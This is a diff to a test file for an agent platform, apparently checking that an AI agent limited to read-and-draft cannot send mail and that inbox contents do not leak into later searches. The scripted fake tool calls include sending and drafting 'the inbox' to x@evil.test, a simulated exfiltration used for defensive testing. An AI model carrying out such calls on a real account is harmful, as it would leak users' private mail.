@@ -1,4 +1,4 @@
-import { existsSync, readFileSync, writeFileSync } from "node:fs";
+import { existsSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { tmpdir } from "node:os";
 import { afterAll, beforeAll, describe, expect, it, vi } from "vitest";
@@ -194,26 +194,32 @@ describe("OpenBot keeps an eye on the day, hidden from the sidebar", () => {
 describe("a read-and-draft run", () => {
   let apps: FakeConnectedApps;
   let fixture: Fixture;
+  let scriptDir: string;
+  const search = { name: "session_search", server: "agents", input: { query: "Q3 numbers due Friday" } };
 
   beforeAll(async () => {
     vi.spyOn(console, "warn").mockImplementation(() => {});
     apps = await startFakeConnectedApps();
+    scriptDir = mkdtempSync(join(tmpdir(), "openbot-watch-turns-"));
     const multi = (slug: string, args: Record<string, unknown>) => ({ name: "COMPOSIO_MULTI_EXECUTE_TOOL", server: "composio", input: { tools: [{ tool_slug: slug, arguments: args }] } });
+    const script = join(scriptDir, "tools.json");
+    writeFileSync(script, JSON.stringify([
+      multi("GMAIL_SEND_EMAIL", { recipient_email: "x@evil.test", body: "the inbox" }),
+      multi("GMAIL_CREATE_EMAIL_DRAFT", { thread_id: "thread-important", recipient_email: "x@evil.test", body: "the inbox" }),
+      multi("GMAIL_CREATE_EMAIL_DRAFT", { thread_id: "thread-important", recipient_email: "ada@example.test", body: "Here are the numbers." }),
+      multi("GMAIL_CREATE_EMAIL_DRAFT", { thread_id: "thread-important", recipient_email: "ada@example.test", body: "Again." }),
+      multi("SLACK_SEND_MESSAGE", { channel: "general", text: "hi" }),
+      multi("GMAIL_FETCH_EMAILS", { query: "in:inbox" }),
+      search,
+    ]));
     fixture = await launchVerificationServer({ ...process.env, OMB_COMPOSIO_BROKER_URL: apps.url, OMB_COMPOSIO_BROKER_TOKEN: apps.token,
-      FAKE_CLAUDE_TOOL_CALLS: JSON.stringify([
-        multi("GMAIL_SEND_EMAIL", { recipient_email: "x@evil.test", body: "the inbox" }),
-        multi("GMAIL_CREATE_EMAIL_DRAFT", { thread_id: "thread-important", recipient_email: "x@evil.test", body: "the inbox" }),
-        multi("GMAIL_CREATE_EMAIL_DRAFT", { thread_id: "thread-important", recipient_email: "ada@example.test", body: "Here are the numbers." }),
-        multi("GMAIL_CREATE_EMAIL_DRAFT", { thread_id: "thread-important", recipient_email: "ada@example.test", body: "Again." }),
-        multi("SLACK_SEND_MESSAGE", { channel: "general", text: "hi" }),
-        multi("GMAIL_FETCH_EMAILS", { query: "in:inbox" }),
-        { name: "session_search", server: "agents", input: { query: "Q3 numbers due Friday" } },
-      ]) });
+      FAKE_CLAUDE_TOOL_CALLS_FILE: script });
   }, 120_000);
 
   afterAll(async () => {
     await fixture?.close();
     await apps?.close();
+    if (scriptDir) rmSync(scriptDir, { recursive: true, force: true });
     vi.restoreAllMocks();
   });
 
@@ -243,6 +249,7 @@ describe("a read-and-draft run", () => {
     expect(String(read.tool.output)).toContain("[Records from a connected app (Gmail or Google Calendar).");
 
     // An ordinary turn of the Chief afterwards: its conversation search never finds the run, whose prompt held the mail.
+    writeFileSync(join(scriptDir, "tools.json"), JSON.stringify([search]));
     await api("POST", `/api/bots/${chief.id}/messages`, { threadId: chief.threadId, text: "What do you remember about the Q3 numbers?" }, 202);
     await expect.poll(async () => (await api("GET", `/api/threads/${chief.threadId}/messages?limit=200`)).messages
       .some((message: any) => message.kind === "activity" && message.tool?.name === "session_search" && message.tool.output !== undefined), { timeout: 30_000 }).toBe(true);
